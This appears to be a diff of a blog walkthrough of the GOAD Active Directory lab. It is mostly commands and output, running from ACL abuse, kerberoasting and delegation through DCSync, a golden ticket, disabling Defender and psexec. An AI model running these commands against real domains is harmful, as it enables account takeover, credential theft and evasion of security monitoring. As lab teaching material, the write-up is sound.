@@ -17,7 +17,7 @@ We can change the password of `jaime.lannister`
 
 Bloodhound has some helpful tooltips, showing us how to abuse each privilege. For this one we can run the following command to the accounts password. 
 
-```
+```bash
 net rpc password "jaime.lannister" "Fak3P@ssword" -U "sevenkingdoms.local"/"tywin.lannister"%"powerkingftw135" -S "192.168.56.10"
 ```
 
@@ -30,11 +30,11 @@ After compromising jaime, we can see what privileges she has:
 
 GenericWrite allows us to write some attributes of the target. So we can write an SPN into joffrey's account, which makes him kerberoastable. Once he has a SPN, we request a ticket, and it comes back encrypted with his password hash which we can crack offline. 
 
-```
+```bash
 ./targetedKerberoast.py -v -d sevenkingdoms.local -u jaime.lannister -p 'Fak3P@ssword' --dc-ip 192.168.56.10
 ```
 
-```
+```text
 [*] Starting kerberoast attacks
 [*] Fetching usernames from Active Directory with LDAP
 [VERBOSE] SPN added successfully for (joffrey.baratheon)
@@ -55,23 +55,23 @@ Now we continue down the line, and notice that joffrey has writedacl permissions
 
 We can grant tyron.lannister GenericAll permissions, then do a force change password against him using the WriteDacl permissions.
 
-```
+```bash
 impacket-dacledit -action 'write' -rights 'FullControl' -principal 'joffrey.baratheon' -target 'tyron.lannister' 'sevenkingdoms.local'/'joffrey.baratheon':'1killerlion'
 ```
 
-```
+```text
 [*] DACL backed up to dacledit-20261216-165609.bak
 [*] DACL modified successfully!
 ```
 
 
 Now we change the password:
-```
+```bash
 net rpc password "tyron.lannister" "Fak3P@ssword" -U "sevenkingdoms.local"/"joffrey.baratheon"%"1killerlion" -S "192.168.56.10"
 ```
 
 
-```
+```console
 $ nxc smb 192.168.56.10 -u tyron.lannister -p "Fak3P@ssword"
 SMB  192.168.56.10  445  KINGSLANDING  [*] Windows 10 / Server 2019 Build 17763 x64 (name:KINGSLANDING)
 SMB  192.168.56.10  445  KINGSLANDING  [+] sevenkingdoms.local\tyron.lannister:Fak3P@ssword
@@ -86,11 +86,11 @@ and get access!
 tyron has the ability to write himself into the small council group, so lets do it. 
 
 
-```
+```bash
 bloodyAD --host 192.168.56.10 -d sevenkingdoms.local -u tyron.lannister -p 'Fak3P@ssword' add groupMember "Small Council" tyron.lannister
 ```
 
-```
+```console
 [+] tyron.lannister added to Small Council
 
 $ net rpc group members "Small Council" -U 'sevenkingdoms.local/tyron.lannister%Fak3P@ssword' -S 192.168.56.10
@@ -110,11 +110,11 @@ Ok, added! Moving down the chain, we can see small council has the rights to add
 ![BloodHound: the Small Council group has AddMember over the DragonStone group](/assets/images/goad/bloodhound-small-council-addmember-dragonstone.png)
 
 
-```
+```bash
 net rpc group addmem "DragonStone" "tyron.lannister" -U "sevenkingdoms.local"/"tyron.lannister"%"Fak3P@ssword" -S "192.168.56.10"
 ```
 
-```
+```console
 $ net rpc group members "DragonStone" -U 'sevenkingdoms.local/tyron.lannister%Fak3P@ssword' -S 192.168.56.10
 SEVENKINGDOMS\tyron.lannister
 ```
@@ -131,10 +131,10 @@ This is a 3 step process for exploiting this misconfiguration. We must:
 3. Add ourselves as a member of the group
 
 First we make ourselves the owner:
-```
+```bash
 impacket-owneredit -action write -new-owner 'tyron.lannister' -target 'KINGSGUARD' 'sevenkingdoms.local'/'tyron.lannister':'Fak3P@ssword' -dc-ip '192.168.56.10'
 ```
-```
+```text
 Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
 [*] Current owner information below
@@ -145,10 +145,10 @@ Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 ```
 
 Second we grant ourselves permissions on it:
-```
+```bash
 impacket-dacledit -action 'write' -rights 'WriteMembers' -principal 'tyron.lannister' -target-dn 'CN=KINGSGUARD,OU=CROWNLANDS,DC=SEVENKINGDOMS,DC=LOCAL' 'sevenkingdoms.local'/'tyron.lannister':'Fak3P@ssword'
 ```
-```
+```text
 Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
 /usr/share/doc/python3-impacket/examples/dacledit.py instead.
@@ -159,10 +159,10 @@ Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
 Now we can add ourselves to the group, the same way we did earlier with `bloodyad`
 
-```
+```bash
 bloodyad --host 192.168.56.10 -d sevenkingdoms.local -u tyron.lannister -p 'Fak3P@ssword' add groupMember "Kingsguard" tyron.lannister
 ```
-```
+```text
 [+] tyron.lannister added to Kingsguard
 ```
 
@@ -172,10 +172,10 @@ Okay, next chain we have GenericAll permissions on `stannis.baratheon`, so lets 
 
 ![BloodHound: the Kingsguard group has GenericAll over stannis.baratheon](/assets/images/goad/bloodhound-kingsguard-genericall-stannis.png)
 
-```
+```bash
 net rpc password "stannis.baratheon" "Fak3P@ssword" -U "sevenkingdoms.local"/"tyron.lannister"%"Fak3P@ssword" -S "192.168.56.10"
 ```
-```
+```console
 $ nxc smb 192.168.56.10 -u stannis.baratheon -p "Fak3P@ssword"
 SMB  192.168.56.10  445  KINGSLANDING  [*] Windows 10 / Server 2019 Build 17763 x64 (name:KINGSLANDING) (domain:sevenkingdoms.local) (signing:True) (SMBv1:None) (Null Auth:True)
 SMB  192.168.56.10  445  KINGSLANDING  [+] sevenkingdoms.local\stannis.baratheon:Fak3P@ssword
@@ -195,10 +195,10 @@ We do this in 3 steps
 
 1. We create an attacker-controlled computer account and add it via impacket's `addcomputer.py` script.
 
-```
+```bash
 impacket-addcomputer -method LDAPS -computer-name "KALI-ATTACKER$" -computer-pass "Fak3P@ssword" -dc-ip 192.168.56.10 'sevenkingdoms.local/stannis.baratheon:Fak3P@ssword'
 ```
-```
+```text
 Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
 [*] Successfully added machine account KALI-ATTACKER$ with password Fak3P@ssword.
@@ -209,10 +209,10 @@ We arent adding anything to the domain yet, just creating on our local system.
 
 2. Configure the target object so the attacker-controlled computer delegates to it. 
 
-```
+```bash
 impacket-rbcd -delegate-from 'KALI-ATTACKER$' -delegate-to "KINGSLANDING$" -action write -dc-ip 192.168.56.10 'sevenkingdoms.local/stannis.baratheon:Fak3P@ssword'
 ```
-```
+```text
 Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
 [*] Attribute msDS-AllowedToActOnBehalfOfOtherIdentity is empty
@@ -226,27 +226,27 @@ Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
 3. Get the service ticket for the service name we want to pretend to be admin for. 
 
-```
+```bash
 impacket-getST -spn 'host/kingslanding.sevenkingdoms.local' -impersonate 'Administrator' -dc-ip 192.168.56.10 'sevenkingdoms.local/KALI-ATTACKER$:Fak3P@ssword'
 ```
 
 Now that we have the admin account's ticket, we can do a DCSync attack and root the domain
 
 First export the ticket so we can pass it to impacket commands:
-```
+```bash
 export KRB5CCNAME='Administrator@host_kingslanding.sevenkingdoms.local@SEVENKINGDOMS.LOCAL.ccache'
 ```
 
 
 So we pass the ticket with secretsdump to get the Administrator hash
 
-```
+```bash
 impacket-secretsdump -k -no-pass -use-vss -dc-ip 192.168.56.10 'sevenkingdoms.local/Administrator@kingslanding.sevenkingdoms.local'
 ```
 
 The output is difficult to read, but we get the machine-account hash for kingslanding (ntlm, aes, cbc, etc), NTLM is what we are interested in (at the bottom)
 
-```
+```text
 SEVENKINGDOMS\KINGSLANDING$:aes256-cts-hmac-sha1-96:1335cb0e6887fbcd9abf1938a27e4bb49a87e90e6398...
 SEVENKINGDOMS\KINGSLANDING$:aes128-cts-hmac-sha1-96:ccc0f4c9f1b93bf5c027b41af594f86c
 SEVENKINGDOMS\KINGSLANDING$:des-cbc-md5:bce54f7c8562a1f1
@@ -257,7 +257,7 @@ SEVENKINGDOMS\KINGSLANDING$:aad3b435b51404eeaad3b435b51404ee:bb1a6d0a8f85beef615
 
 Now we can DCSync properly
 
-```
+```console
 $ nxc smb 192.168.56.10 -u 'KINGSLANDING$' -H 'bb1a6d0a8f85beef6150ada401bc9e00' --ntds
 SMB  192.168.56.10  445  KINGSLANDING  [*] Windows 10 / Server 2019 Build 17763 x64 (name:KINGSLANDING) (domain:sevenkingdoms.local)
 SMB  192.168.56.10  445  KINGSLANDING  [+] sevenkingdoms.local\KINGSLANDING$:bb1a6d0a8f85beef6150ada401bc9e00
@@ -298,11 +298,11 @@ We need 3 ingredients:
 
 We're just missing the SID, so lets get that now
 
-```
+```bash
 impacket-lookupsid 'sevenkingdoms.local/KINGSLANDING$@192.168.56.10' -hashes ':bb1a6d0a8f85beef6150ada401bc9e00'
 ```
 
-```
+```text
 Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
 [*] Brute forcing SIDs at 192.168.56.10
@@ -312,11 +312,11 @@ Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
 Now we can forge the ticket
 
-```
+```bash
 impacket-ticketer -nthash "bb1a6d0a8f85beef6150ada401bc9e00" -domain-sid S-1-5-21-158506862-4270856789-2850283384 -domain sevenkingdoms.local Administrator
 ```
 
-```
+```text
 Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
 [*] Creating basic skeleton ticket and PAC Infos
@@ -336,7 +336,7 @@ We can now edit any service, group, etc with our golden ticket.
 
 I was having a really hard time with antivirus. So I had to go back up, grab the administrator hash, evil-winrm in, disable windows AV, and then psexec in using our hash to show RCE proof via PtT
 
-```
+```console
 $ evil-winrm -i 192.168.56.10 -u Administrator -H c66d72021a2d4744409969a581a1705e
 Evil-WinRM shell v4.1
 Info: Establishing connection to remote endpoint
@@ -344,13 +344,13 @@ Info: Connection successful
 *Evil-WinRM* PS C:\Users\administrator\Documents> whoami
 sevenkingdoms\administrator
 ```
-```
+```powershell
 *Evil-WinRM* PS C:\> Set-MpPreference -DisableRealtimeMonitoring $true
 *Evil-WinRM* PS C:\> Set-MpPreference -SubmitSamplesConsent NeverSend
 *Evil-WinRM* PS C:\> Set-MpPreference -MAPSReporting Disable
 ```
 
-```
+```console
 $ impacket-psexec -k -no-pass 'sevenkingdoms.local/Administrator@kingslanding.sevenkingdoms.local'
 Impacket v0.13.1 - Copyright Fortra, LLC and its affiliated companies
 
